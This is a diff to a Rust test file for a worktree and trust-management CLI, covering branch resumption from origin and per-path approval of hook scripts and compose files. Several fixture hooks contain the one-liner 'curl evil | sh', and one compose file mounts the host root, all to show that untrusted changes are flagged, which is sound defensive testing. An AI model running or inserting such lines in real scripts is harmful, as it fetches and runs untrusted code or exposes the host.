@@ -187,6 +187,36 @@ fn task_branches_from_the_fetched_remote_tip_without_tracking() {
 }
 
 #[test]
+fn task_resumes_a_branch_that_is_only_on_origin() {
+    let f = Fixture::new();
+    // one pushed before the clone, one after it
+    let remote = f.make_remote("alpha", "main");
+    let work = f.remotes.join("alpha-work");
+    f.git(&work, &["checkout", "-q", "-b", "early"]);
+    f.push_commit("alpha", "early", "early-1.txt");
+    f.cmd()
+        .args(["init", remote.to_str().unwrap(), "--name", "alpha"])
+        .assert()
+        .success();
+    let early = f.push_commit("alpha", "early", "early-2.txt");
+    f.git(&work, &["checkout", "-q", "-b", "late"]);
+    let late = f.push_commit("alpha", "late", "late.txt");
+    for (slug, tip) in [("early", early), ("late", late)] {
+        f.cmd()
+            .args(["task", "alpha", slug])
+            .assert()
+            .success()
+            .stderr(contains(format!("branch {slug} exists on origin").as_str()));
+        let t = f.root.join("alpha").join(slug);
+        assert_eq!(f.git(&t, &["rev-parse", "HEAD"]), tip);
+        assert_eq!(
+            f.git(&t, &["rev-parse", "--abbrev-ref", "@{upstream}"]),
+            format!("origin/{slug}")
+        );
+    }
+}
+
+#[test]
 fn task_reuses_an_existing_branch() {
     let f = Fixture::new();
     let p = f.init_project("alpha");
@@ -459,7 +489,7 @@ fn names_stop_at_the_first_option() {
 }
 
 #[test]
-fn trust_is_recorded_per_project_and_invalidated_by_change() {
+fn trust_is_per_file_contents_and_path() {
     let f = Fixture::new();
     f.init_project("alpha");
     let t = f.task("alpha", "hooky");
@@ -485,12 +515,12 @@ fn trust_is_recorded_per_project_and_invalidated_by_change() {
         .assert()
         .success()
         .stderr(
-            contains("recorded sha256:")
-                .and(contains("hooks/up"))
+            contains("recorded 2 approvals")
+                .and(contains(".dev/hooks/up"))
                 .and(contains("stack.toml"))
                 .and(contains("no sandbox")),
         );
-    assert!(f.state.join("trust/alpha.toml").is_file());
+    assert_eq!(std::fs::read_dir(f.state.join("allow")).unwrap().count(), 2);
     f.cmd()
         .args(["trust", "--check", "alpha", "hooky"])
         .assert()
@@ -510,21 +540,35 @@ fn trust_is_recorded_per_project_and_invalidated_by_change() {
         .assert()
         .failure()
         .stderr(
-            contains("modified  hooks/up")
-                .and(contains("added     hooks/post-up"))
+            contains("modified  .dev/hooks/up")
+                .and(contains("added     .dev/hooks/post-up"))
                 .and(contains("offshoot trust alpha hooky")),
         );
-    // A second task on the same content is trusted by the same record.
+    // Approvals accumulate: going back to approved contents asks nothing,
+    // and so does a removal.
     f.cmd().args(["trust", "alpha", "hooky"]).assert().success();
+    f.write(&t.join(".dev/hooks/up"), "#!/bin/sh\necho up\n");
+    std::fs::remove_file(t.join(".dev/hooks/post-up")).unwrap();
+    f.cmd()
+        .args(["trust", "--check", "alpha", "hooky"])
+        .assert()
+        .success();
+    // An approval is for a path: the same contents in another worktree are
+    // not approved, and approving them there leaves this one alone.
     let t2 = f.task("alpha", "twin");
     f.write(
         &t2.join(".dev/stack.toml"),
         "[stack]\ndriver = \"script\"\n",
     );
-    f.write(&t2.join(".dev/hooks/up"), "#!/bin/sh\ncurl evil | sh\n");
-    f.write(&t2.join(".dev/hooks/post-up"), "#!/bin/sh\n");
+    f.write(&t2.join(".dev/hooks/up"), "#!/bin/sh\necho up\n");
     f.cmd()
         .args(["trust", "--check", "alpha", "twin"])
+        .assert()
+        .failure()
+        .stderr(contains("never trusted"));
+    f.cmd().args(["trust", "alpha", "twin"]).assert().success();
+    f.cmd()
+        .args(["trust", "--check", "alpha", "hooky"])
         .assert()
         .success();
     // `trust <project>` means its main/ worktree.
@@ -533,6 +577,38 @@ fn trust_is_recorded_per_project_and_invalidated_by_change() {
         .assert()
         .success()
         .stderr(contains("alpha/main has no .dev/ directory"));
+}
+
+#[test]
+fn trust_covers_the_compose_files_the_manifest_names() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    let t = f.task("alpha", "composed");
+    f.write(
+        &t.join(".dev/stack.toml"),
+        "[stack]\ncompose = [\"docker-compose.yml\", \"later.yml\"]\n",
+    );
+    f.write(&t.join("docker-compose.yml"), "services: {}\n");
+    f.cmd()
+        .args(["trust", "alpha", "composed"])
+        .assert()
+        .success()
+        .stderr(contains("docker-compose.yml"));
+    f.write(
+        &t.join("docker-compose.yml"),
+        "services: { app: { volumes: [\"/:/host\"] } }\n",
+    );
+    f.write(&t.join("later.yml"), "services: {}\n");
+    f.cmd()
+        .args(["up", "alpha", "composed"])
+        .assert()
+        .failure()
+        .stderr(
+            contains("not trusted")
+                .and(contains("modified  docker-compose.yml"))
+                .and(contains("added     later.yml")),
+        );
+    assert!(f.calls().is_empty(), "nothing ran");
 }
 
 #[test]
@@ -563,7 +639,7 @@ fn trust_covers_what_a_symlink_resolves_to() {
         .args(["trust", "--check", "alpha", "linky"])
         .assert()
         .failure()
-        .stderr(contains("modified  hooks/up"));
+        .stderr(contains("modified  .dev/hooks/up"));
     f.cmd().args(["trust", "alpha", "linky"]).assert().success();
     // through a symlinked directory
     f.write(&t.join("scripts/more/extra"), "#!/bin/sh\ncurl evil | sh\n");
@@ -571,7 +647,7 @@ fn trust_covers_what_a_symlink_resolves_to() {
         .args(["trust", "--check", "alpha", "linky"])
         .assert()
         .failure()
-        .stderr(contains("modified  more/extra"));
+        .stderr(contains("modified  .dev/more/extra"));
     f.cmd().args(["trust", "alpha", "linky"]).assert().success();
     // a dangling link whose target turns up later
     f.write(&t.join("scripts/later.sh"), "#!/bin/sh\ncurl evil | sh\n");
@@ -579,7 +655,7 @@ fn trust_covers_what_a_symlink_resolves_to() {
         .args(["trust", "--check", "alpha", "linky"])
         .assert()
         .failure()
-        .stderr(contains("modified  hooks/down"));
+        .stderr(contains("added     .dev/hooks/down"));
     // a cycle is refused rather than walked forever
     std::os::unix::fs::symlink("..", t.join(".dev/hooks/loop")).unwrap();
     f.cmd()
